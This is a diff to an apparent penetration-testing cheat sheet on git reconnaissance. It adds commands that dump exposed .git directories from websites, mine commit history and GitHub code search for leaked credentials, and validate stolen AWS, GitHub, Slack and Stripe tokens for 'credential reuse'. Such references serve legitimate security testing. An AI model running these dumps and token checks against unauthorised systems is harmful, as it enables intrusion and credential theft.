@@ -37,123 +37,299 @@ Git reconnaissance examines repository files and history for information omitted
 
 <details open>
 
-<summary>Repository Inventory</summary>
+<summary>Detecting an Exposed .git</summary>
 
-{% code title="Inspect the working tree without changing it" overflow="wrap" %}
-```bash
-git status --short
-```
-{% endcode %}
-
-{% code title="List tracked paths" overflow="wrap" %}
-```bash
-git ls-files
-```
-{% endcode %}
-
-{% code title="Inspect configured remotes" overflow="wrap" %}
-```bash
-git remote -v
-```
-{% endcode %}
-
-{% code title="List branches and tags" overflow="wrap" %}
-```bash
-git branch -a
-git tag --list
-```
-{% endcode %}
-
-{% code title="Read compact history" overflow="wrap" %}
-```bash
-git log --all --date=iso-strict --format='%h %ad %an %s' -n 30
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>History and Deleted Content</summary>
-
-{% code title="Follow a renamed configuration file" overflow="wrap" %}
-```bash
-git log --follow -- config/app.yml
-```
-{% endcode %}
-
-{% code title="Inspect one historical file" overflow="wrap" %}
-```bash
-git show 'HEAD~1:config/app.yml'
-```
-{% endcode %}
-
-{% code title="Find commits changing a literal string" overflow="wrap" %}
-```bash
-git log --all -S 'API_TOKEN' --oneline -- config/
-```
-{% endcode %}
-
-{% code title="Search diffs with a regex" overflow="wrap" %}
-```bash
-git log --all -G '(password|secret|token)' --oneline -- '*.yml' '*.json'
-```
-{% endcode %}
-
-{% code title="List deleted paths in history" overflow="wrap" %}
-```bash
-git log --all --diff-filter=D --summary
-```
-{% endcode %}
-
-Do not add --lost-found when you only want a read-only inventory.
-
-{% code title="Inspect object integrity without recovery writes" overflow="wrap" %}
-```bash
-git fsck --full --no-reflogs
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Exposure and Triage</summary>
-
-A reference-like response is a lead; some applications return a generic page for every path.
-
-{% code title="Check a deployed Git metadata URL" overflow="wrap" %}
-```bash
-curl --include 'https://app.example.test/.git/HEAD'
-```
-{% endcode %}
-
-{% code title="Compare against a nonexistent metadata path" overflow="wrap" %}
-```bash
-curl --include 'https://app.example.test/.git/probe-7f53-not-found'
-```
-{% endcode %}
-
-{% code title="Search current tracked files for secret-shaped assignments" overflow="wrap" %}
-```bash
-git grep -n -i -E '(api[_-]?key|password|secret)[[:space:]]*[:=]'
-```
-{% endcode %}
-
-{% code title="Identify embedded submodule locations" overflow="wrap" %}
-```bash
-git show HEAD:.gitmodules
-```
-{% endcode %}
-
-{% code title="Record a historical exposure precisely" overflow="wrap" %}
+{% code title="Inspect the body, not just the status — soft 404s return 200" overflow="wrap" %}
 ```text
-Repository and commit identifier
-Affected path and line
-Value type, with secret redacted
-First and last known exposure
-Whether the value was rotated
-Current deployment exposure
+curl -s -o /dev/null -w "%{http_code}" https://example.com/.git/HEAD
+```
+{% endcode %}
+
+{% code title="Reveals where the real source lives" overflow="wrap" %}
+```text
+curl -s https://example.com/.git/config
+```
+{% endcode %}
+
+{% code title="Goldmine of object hashes + author PII" overflow="wrap" %}
+```text
+curl -s https://example.com/.git/logs/HEAD
+```
+{% endcode %}
+
+{% code title="Directory listing enabled = trivial dump" overflow="wrap" %}
+```text
+curl -s https://example.com/.git/ | grep -i 'index of'
+```
+{% endcode %}
+
+{% code title="Mass-detection across scope" overflow="wrap" %}
+```text
+nuclei -u https://example.com -t http/exposures/configs/git-config.yaml
+```
+{% endcode %}
+
+{% code title="Pair with subdomain enumeration output" overflow="wrap" %}
+```text
+for h in $(cat hosts.txt); do echo -n "$h "; curl -sk -o /dev/null -w "%{http_code}\n" "https://$h/.git/HEAD"; done
+```
+{% endcode %}
+
+{% code title="Don&#x27;t forget non-git VCS metadata" overflow="wrap" %}
+```text
+curl -s https://example.com/.svn/wc.db -o wc.db && sqlite3 wc.db 'select local_relpath from NODES;'
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Dumping &amp; Reconstructing the Repo</summary>
+
+{% code title="pip install git-dumper" overflow="wrap" %}
+```text
+git-dumper https://example.com/.git/ ./loot
+```
+{% endcode %}
+
+{% code title="Throttle to avoid tripping WAF/rate limits" overflow="wrap" %}
+```text
+git-dumper --threads 12 --retry 3 https://example.com/.git/ ./loot
+```
+{% endcode %}
+
+{% code title="Classic fallback dumper" overflow="wrap" %}
+```text
+GitTools/Dumper/gitdumper.sh https://example.com/.git/ ./loot
+```
+{% endcode %}
+
+{% code title="Recovers history when checkout fails" overflow="wrap" %}
+```text
+GitTools/Extractor/extractor.sh ./loot ./extracted
+```
+{% endcode %}
+
+{% code title="Materialize source from rebuilt .git" overflow="wrap" %}
+```text
+cd loot && git checkout -- . && git status
+```
+{% endcode %}
+
+{% code title="Unreferenced objects = deleted secrets" overflow="wrap" %}
+```text
+git fsck --full --unreachable --dangling
+```
+{% endcode %}
+
+{% code title="Read objects directly when checkout is broken" overflow="wrap" %}
+```text
+git cat-file -p <blob-sha>
+```
+{% endcode %}
+
+{% code title="Index-driven recovery without listing" overflow="wrap" %}
+```text
+curl -s https://example.com/.git/index | git ls-files --stage --debug || python3 -c "import dulwich"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Mining Commit History for Secrets</summary>
+
+{% code title="HEAD is clean ≠ history is clean" overflow="wrap" %}
+```text
+git log --all --full-history -p | grep -iE 'password|secret|api[_-]?key|token|aws_'
+```
+{% endcode %}
+
+{% code title="Locate the add/remove commit precisely" overflow="wrap" %}
+```text
+git log -p -S 'AKIA' --all
+```
+{% endcode %}
+
+{% code title="Deleted sensitive files are still in objects" overflow="wrap" %}
+```text
+git log --all --diff-filter=D --name-only | grep -iE '\.env|\.pem|id_rsa|credentials|config\.(json|yml)'
+```
+{% endcode %}
+
+{% code title="Time-travel to the file&#x27;s leaked state" overflow="wrap" %}
+```text
+git show <sha>:path/to/.env
+```
+{% endcode %}
+
+{% code title="Full object-to-path inventory" overflow="wrap" %}
+```text
+git rev-list --objects --all | grep -iE '\.env|\.pem|\.pfx|\.kdbx|backup'
+```
+{% endcode %}
+
+{% code title="Rewrites frequently leave the original behind" overflow="wrap" %}
+```text
+git for-each-ref --format='%(refname)' | grep -E 'stash|original|backup' ; git stash list
+```
+{% endcode %}
+
+{% code title="History doubles as a people-and-email dump" overflow="wrap" %}
+```text
+git log --all --source --remotes --pretty=format:'%h %an <%ae> %s'
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>GitHub / GitLab Code Dorking</summary>
+
+{% code title="Scope to org:/repo: you&#x27;re permitted to test" overflow="wrap" %}
+```text
+org:exampleorg AWS_SECRET_ACCESS_KEY
+```
+{% endcode %}
+
+{% code title="Target credential-bearing filenames" overflow="wrap" %}
+```text
+org:exampleorg filename:.env DB_PASSWORD
+```
+{% endcode %}
+
+{% code title="CI/CD and config files are secret-heavy" overflow="wrap" %}
+```text
+org:exampleorg path:**/*.yml "password:" OR "client_secret:"
+```
+{% endcode %}
+
+{% code title="Catch leaks in personal repos, not just the org" overflow="wrap" %}
+```text
+"@example.com" "-----BEGIN OPENSSH PRIVATE KEY-----"
+```
+{% endcode %}
+
+{% code title="Batch the manual dorks via API" overflow="wrap" %}
+```text
+github-dorks -d example.com  (or trufflehog / gitrob across org repos)
+```
+{% endcode %}
+
+{% code title="High-signal token prefixes" overflow="wrap" %}
+```text
+https://github.com/search?q=org%3Aexampleorg+xoxb-&type=code
+```
+{% endcode %}
+
+{% code title="Gists/pastes escape repo scanning" overflow="wrap" %}
+```text
+site:gist.github.com "example.com" password
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Automated Secret Scanning — gitleaks &amp; TruffleHog</summary>
+
+{% code title="Scans all of history by default" overflow="wrap" %}
+```text
+gitleaks detect --source ./loot --report-format json --report-path gitleaks.json
+```
+{% endcode %}
+
+{% code title="Cover all branches + verbose triage" overflow="wrap" %}
+```text
+gitleaks detect --source . --log-opts="--all --full-history" -v
+```
+{% endcode %}
+
+{% code title="Verification = active keys, not dead strings" overflow="wrap" %}
+```text
+trufflehog git file://./loot --only-verified
+```
+{% endcode %}
+
+{% code title="Org-wide scan, no local clone needed" overflow="wrap" %}
+```text
+trufflehog github --org=exampleorg --only-verified --json
+```
+{% endcode %}
+
+{% code title="Bound the scan for large repos" overflow="wrap" %}
+```text
+trufflehog git file://. --since-commit HEAD~50 --branch main
+```
+{% endcode %}
+
+{% code title="Scan loose files, not a repo" overflow="wrap" %}
+```text
+gitleaks detect --source . --no-git
+```
+{% endcode %}
+
+{% code title="Dedup-focused alternative scanner" overflow="wrap" %}
+```text
+noseyparker scan ./loot && noseyparker report
+```
+{% endcode %}
+
+{% code title="Mirrors common pre-commit defenses" overflow="wrap" %}
+```text
+git secrets --scan-history
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Validating &amp; Weaponizing Found Secrets</summary>
+
+{% code title="Set the key in ~/.aws/credentials as [loot]" overflow="wrap" %}
+```text
+aws sts get-caller-identity --profile loot
+```
+{% endcode %}
+
+{% code title="Response header reveals token scopes" overflow="wrap" %}
+```text
+curl -s https://api.github.com/user -H "Authorization: Bearer ghp_xxxx"
+```
+{% endcode %}
+
+{% code title="Maps the token to a workspace" overflow="wrap" %}
+```text
+curl -s https://slack.com/api/auth.test -d token=xoxb-xxxx
+```
+{% endcode %}
+
+{% code title="sk_live_ = production payments access" overflow="wrap" %}
+```text
+curl -s https://api.stripe.com/v1/account -u sk_live_xxxx:
+```
+{% endcode %}
+
+{% code title="Offload validation to TruffleHog detectors" overflow="wrap" %}
+```text
+trufflehog --help | grep -A2 detectors  # 800+ verifiers built in
+```
+{% endcode %}
+
+{% code title="Leaked secrets feed credential reuse" overflow="wrap" %}
+```text
+jq -r '.foundSecrets[].secret' gitleaks.json | sort -u > secrets.txt
+```
+{% endcode %}
+
+{% code title="Rotation, not deletion — the blob survives" overflow="wrap" %}
+```text
+Document: commit SHA, file path, key prefix, scopes, validation timestamp
 ```
 {% endcode %}
 
